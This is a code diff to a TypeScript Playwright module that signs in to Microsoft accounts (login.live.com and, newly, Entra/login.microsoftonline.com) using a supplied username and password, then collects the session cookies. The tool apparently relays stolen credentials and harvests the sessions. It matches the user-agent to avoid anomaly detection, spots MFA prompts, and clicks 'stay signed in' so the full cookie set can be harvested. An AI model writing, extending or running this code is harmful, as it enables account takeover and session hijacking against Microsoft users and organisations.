@@ -1,5 +1,9 @@
 import { chromium, type Browser, type BrowserContext, type Page } from "playwright-core";
-import type { HarvestedCookie } from "./ms-relay";
+import {
+  aadAuthorizeUrl,
+  type HarvestedCookie,
+  type RelaySource,
+} from "./ms-relay";
 import { joinLog } from "./logs-dir";
 
 /*
@@ -35,6 +39,14 @@ import { joinLog } from "./logs-dir";
      the password field behind a Use your password link. Step A clicks
      that link, waits out a short pane-swap cooldown, then keeps looking
      for the password field.
+  7. Two sources, two start pages. login.live.com identifiers start at
+     login.srf as before. login.microsoftonline.com identifiers start at
+     the Entra authorize URL (NOTES.md #10), where the page keeps both
+     inputs in the DOM from load with the password input parked off-card.
+     Pane readiness therefore keys on the input's box width, not on the
+     element's presence or Playwright visibility, both of which are true
+     before the identifier step runs. Entra success lands on the
+     nativeclient redirect (same host, code= in the query).
 */
 
 export type RelayOutcome =
@@ -56,9 +68,16 @@ export type RelayVerdict = {
 };
 
 const LOGIN_URL = "https://login.live.com/login.srf?mkt=EN-US&lc=1033";
+/* Per-source selectors, never merged into one list: a merged list can
+   resolve to two elements on one host and trip Playwright strict mode.
+   Probed live (probe-entra-dom): Entra names the identifier input
+   loginfmt (autocomplete="username webauthn", which the exact-match
+   autocomplete selector misses) and the submit #idSIButton9. */
 const IDENTIFIER_SELECTOR = '#usernameEntry, input[autocomplete="username"]';
+const ENTRA_IDENTIFIER_SELECTOR = 'input[name="loginfmt"]';
 const PASSWORD_SELECTOR = 'input[name="passwd"], #passwordEntry';
 const NEXT_SELECTOR = 'button[data-testid="primaryButton"], #idSIButton9';
+const ENTRA_NEXT_SELECTOR = "#idSIButton9";
 /* The escape hatch Microsoft shows on the Verify-your-email pane. Live
    DOM (NOTES.md #12): span[role="button"], no anchor tag, so the text
    engine finds it where a CSS tag selector misses. */
@@ -128,7 +147,7 @@ function classifyBody(text: string): RelayOutcome | null {
   const t = text.toLowerCase();
   if (!t) return null;
   if (
-    /verify your email|send a code|enter the code|already received a code|we.?ll send a code/.test(
+    /verify your email|send a code|enter the code|already received a code|we.?ll send a code|verify your identity|approve sign in|enter code|open your authenticator/.test(
       t,
     )
   ) {
@@ -214,6 +233,58 @@ function onLoginLive(url: string): boolean {
   }
 }
 
+/* Entra counterparts. The credential flow sits on the authorize URL of
+   login.microsoftonline.com, but an MSA-backed identifier hands off to
+   login.live.com mid-journey (probed: oauth20_authorize.srf with the
+   username in the query), so both hosts count as in-flow. Success is
+   the nativeclient redirect carrying an authorization code, or a hop
+   to an unrelated host. nativeclient WITHOUT a code is an error page:
+   neither in-flow nor accepted, so the caller classifies it or times
+   out fail-closed. */
+function entraInFlow(url: string): boolean {
+  try {
+    const u = new URL(url);
+    if (u.hostname === "login.live.com") return true;
+    if (u.hostname !== "login.microsoftonline.com") return false;
+    if (u.pathname.includes("nativeclient")) return false;
+    return !u.searchParams.has("code");
+  } catch {
+    return false;
+  }
+}
+
+function entraAccepted(url: string): boolean {
+  try {
+    const u = new URL(url);
+    if (u.hostname === "login.microsoftonline.com") {
+      return (
+        u.pathname.includes("nativeclient") && u.searchParams.has("code")
+      );
+    }
+    if (u.hostname === "login.live.com") return false;
+    return true;
+  } catch {
+    return false;
+  }
+}
+
+/* The pane signal for a source. live.com swaps panes in an SPA: the
+   password input only exists once the pane renders. Entra keeps both
+   inputs in the DOM from load, password parked off-card at ~10px until
+   the identifier step, then moved in-card at ~348px. Key on the box
+   width so the parked input can never read as a ready pane. */
+async function passwordPaneReady(page: Page, entra: boolean): Promise<boolean> {
+  const el = page.locator(PASSWORD_SELECTOR).first();
+  try {
+    if ((await el.count()) === 0) return false;
+    if (!entra) return true;
+    const box = await el.boundingBox();
+    return !!box && box.width >= 100;
+  } catch {
+    return false;
+  }
+}
+
 /* The UA must agree with the Client Hints the browser sends on its own,
    or the mismatch itself reads as an anomaly. Version comes from the
    running browser, never a hardcoded major, and the platform matches
@@ -235,6 +306,7 @@ function chromeUA(browser: Browser): string {
 
 async function collectCookies(
   context: BrowserContext,
+  source: RelaySource,
 ): Promise<HarvestedCookie[]> {
   const cookies = await context.cookies();
   return cookies.map((c) => ({
@@ -245,7 +317,7 @@ async function collectCookies(
     expiry: c.expires === -1 ? 0 : Math.round(c.expires),
     name: c.name,
     value: c.value,
-    source: "login.live.com" as const,
+    source,
   }));
 }
 
@@ -369,12 +441,22 @@ async function snapFailure(page: Page, outcome: string): Promise<void> {
 
 /**
  * Drives the live Microsoft sign-in for one identifier and password.
+ * `source` picks the host: login.live.com starts at login.srf,
+ * login.microsoftonline.com starts at the Entra authorize URL.
  * Returns a structured verdict, never throws.
  */
 export async function relaySignIn(opts: {
   identifier: string;
   password: string;
+  source?: RelaySource;
 }): Promise<RelayVerdict> {
+  const source: RelaySource =
+    opts.source === "login.microsoftonline.com"
+      ? "login.microsoftonline.com"
+      : "login.live.com";
+  const entra = source === "login.microsoftonline.com";
+  const startUrl = entra ? aadAuthorizeUrl() : LOGIN_URL;
+
   const fail = (outcome: RelayOutcome, detail: string): RelayVerdict => ({
     outcome,
     detail,
@@ -401,26 +483,37 @@ export async function relaySignIn(opts: {
       return {
         outcome,
         detail,
-        msCookies: context ? await collectCookies(context) : [],
+        msCookies: context ? await collectCookies(context, source) : [],
         finalUrl: page.url(),
       };
     };
 
-    await page.goto(LOGIN_URL, {
+    /* Source decides the host rules. entraInFlow keeps the MSA handoff
+       (login.live.com inside the Entra journey) inside the flow; only
+       the nativeclient redirect, an authorization code, or a hop to an
+       unrelated host counts as accepted. */
+    const inFlow = (url: string): boolean =>
+      entra ? entraInFlow(url) : onSignInPage(url);
+    const accepted = (url: string): boolean =>
+      entra ? entraAccepted(url) : !onLoginLive(url);
+    const idSelector = entra ? ENTRA_IDENTIFIER_SELECTOR : IDENTIFIER_SELECTOR;
+    const nextSelector = entra ? ENTRA_NEXT_SELECTOR : NEXT_SELECTOR;
+
+    await page.goto(startUrl, {
       waitUntil: "domcontentloaded",
       timeout: GOTO_TIMEOUT_MS,
     });
     await page
-      .waitForSelector(IDENTIFIER_SELECTOR, { timeout: PANE_WAIT_MS })
+      .waitForSelector(idSelector, { timeout: PANE_WAIT_MS })
       .catch(() => null);
-    if ((await page.locator(IDENTIFIER_SELECTOR).count()) === 0) {
+    if ((await page.locator(idSelector).count()) === 0) {
       return await done("transport_error", "identifier field never rendered");
     }
     /* Anything present now is environment, not a verdict. */
     const baseline = await cookieNames(context);
 
-    await page.fill(IDENTIFIER_SELECTOR, opts.identifier);
-    await page.click(NEXT_SELECTOR);
+    await page.fill(idSelector, opts.identifier);
+    await page.click(nextSelector);
 
     /* Step A: wait for the password pane, an identifier error, a
        non-password pane (passkey, code), or a navigation off login.srf.
@@ -434,7 +527,7 @@ export async function relaySignIn(opts: {
 
     while (Date.now() < paneDeadline) {
       try {
-        if ((await page.locator(PASSWORD_SELECTOR).count()) > 0) {
+        if (await passwordPaneReady(page, entra)) {
           sawPasswordPane = true;
           break;
         }
@@ -459,11 +552,12 @@ export async function relaySignIn(opts: {
           }
         }
 
-        /* A hop off the sign-in page (authfinish, passkey bridge) means
-           the flow decided something without showing us a pane. Settle,
-           then read it. Host plus path, never a substring: the passkey
-           bridge embeds cancelUrl=...login.srf... in its query. */
-        if (!onSignInPage(page.url())) {
+        /* A hop out of the credential flow (authfinish, passkey bridge,
+           nativeclient) means the flow decided something without showing
+           us a pane. Settle, then read it. inFlow is host plus path per
+           source, never a substring: the passkey bridge embeds
+           cancelUrl=...login.srf... in its query. */
+        if (!inFlow(page.url())) {
           navigated = true;
           break;
         }
@@ -491,7 +585,30 @@ export async function relaySignIn(opts: {
     if (navigated) {
       const navDeadline = Date.now() + NAV_SETTLE_MS;
       while (Date.now() < navDeadline) {
-        if ((await page.locator(PASSWORD_SELECTOR).count()) > 0) {
+        if (accepted(page.url())) {
+          /* The flow landed on its accept URL before a password pane
+             ever showed. Give cookies a beat, then take the URL as
+             proof only if nothing classifies against it. */
+          const graceDeadline = Date.now() + OFF_HOST_COOKIE_GRACE_MS;
+          while (Date.now() < graceDeadline) {
+            const issued = await freshSessionCookies(context, baseline);
+            if (issued.length > 0) {
+              return await done(
+                "success",
+                `session cookies issued after navigation: ${issued.join(", ")}`,
+              );
+            }
+            await sleep(300);
+          }
+          const accBody = await bodyText(page);
+          const accKind = classifyBody(accBody);
+          if (accKind) return await done(accKind, snippet(accBody));
+          return await done(
+            "success",
+            `page reached accept URL ${page.url()}`,
+          );
+        }
+        if (await passwordPaneReady(page, entra)) {
           sawPasswordPane = true;
           break;
         }
@@ -517,7 +634,7 @@ export async function relaySignIn(opts: {
         if (kind) return await done(kind, snippet(body));
         return await done(
           "transport_error",
-          `page left login.srf for ${page.url()} without a verdict${
+          `page left the credential flow for ${page.url()} without a verdict${
             body ? `: ${snippet(body)}` : ""
           }`,
         );
@@ -537,7 +654,7 @@ export async function relaySignIn(opts: {
        watch for the three accept signs against every reject string. */
     await page.fill(PASSWORD_SELECTOR, opts.password);
     await page
-      .click(NEXT_SELECTOR)
+      .click(nextSelector)
       .catch(() => page.keyboard.press("Enter").catch(() => undefined));
 
     const verdictDeadline = Date.now() + VERDICT_WAIT_MS;
@@ -551,7 +668,7 @@ export async function relaySignIn(opts: {
           );
         }
 
-        if (!onLoginLive(page.url())) {
+        if (accepted(page.url())) {
           /* A redirect off host usually sets cookies on the way past.
              Give the chain a grace window; only a proven cookie or a
            readable error ends it early. */
@@ -571,7 +688,7 @@ export async function relaySignIn(opts: {
           if (offKind) return await done(offKind, snippet(offBody));
           return await done(
             "success",
-            `page left login.live.com for ${page.url()}`,
+            `page left the credential flow for ${page.url()}`,
           );
         }
 
@@ -586,7 +703,7 @@ export async function relaySignIn(opts: {
           /* The KMSI pane proves the credentials were accepted. Answer
              Yes so the full cookie set lands, then harvest. */
           await page
-            .click(NEXT_SELECTOR)
+            .click(nextSelector)
             .catch(() => page.keyboard.press("Enter").catch(() => undefined));
           const kmsiDeadline = Date.now() + KMSI_WAIT_MS;
           while (Date.now() < kmsiDeadline) {
